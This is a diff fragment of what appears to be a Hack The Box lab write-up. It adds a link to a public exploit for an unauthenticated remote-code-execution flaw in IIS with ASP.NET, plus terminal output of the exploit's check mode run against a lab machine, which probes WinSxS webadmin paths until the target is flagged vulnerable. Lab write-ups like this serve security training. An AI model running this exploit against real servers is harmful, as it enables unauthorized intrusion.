@@ -69,4 +69,34 @@ https://www.slcyber.io/research/nemesiis-writeup
 
 https://github.com/l3tchupkt/NemesIIS-CVE-2026-142748
 
+```python
+❯❯❯ python3 NemesIIS-CVE-2026-142748.py check --target https://10.129.2.111/
+==============================================================
+  NemesIIS - CVE-2026-142748 Exploit
+  IIS + ASP.NET Framework unauthenticated RCE
+  by github.com/l3tchupkt
+==============================================================
+[!] Authorized testing only. You are solely responsible for any
+[!] legal consequences of misuse.
+
+[*] target   : https://10.129.2.111/
+[*] technique: universal
+[*] token    : f10ab5a2b7164e18892530d81407b361
+[*] Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9f8a03f27cbe/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_22a60268a7161780/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/default.aspx -> HTTP/1.1 404 Not Found
+[*] Windows/WinSxS/x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3/default.aspx -> HTTP/1.1 200 OK
+/home/kali/htb/darktrust/NemesIIS-CVE-2026-142748/NemesIIS-CVE-2026-142748.py:611: DeprecationWarning: 'maxsplit' is passed as positional argument
+  name = re.split(r"[\s<>&\"']", name, 1)[0]
+[+] VULNERABLE  hostname=DARKTRUST
+```
+
 
